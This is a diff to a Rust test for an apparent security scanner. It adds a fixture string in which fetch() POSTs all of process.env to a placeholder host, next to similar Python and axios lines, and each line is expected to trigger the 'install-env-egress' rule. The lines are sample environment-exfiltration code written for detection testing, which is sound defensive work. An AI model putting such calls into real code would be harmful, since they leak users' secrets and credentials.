@@ -330,6 +330,7 @@ fn stolen_environment_and_logins_are_found() {
         "import os, requests\nenv = os.environ.copy()\nrequests.post('https://x.invalid', json=env)",
         "import os, requests\nrequests.post('https://x.invalid', data=os.environ.copy())",
         "axios.post('https://x.invalid', process.env)",
+        "fetch('https://x.invalid', {method: 'POST', body: new URLSearchParams({ ...process.env })})",
         "axios.post('https://x.invalid', {e: process.env})",
     ] {
         assert_eq!(txt(t), vec!["install-env-egress"], "{t}");
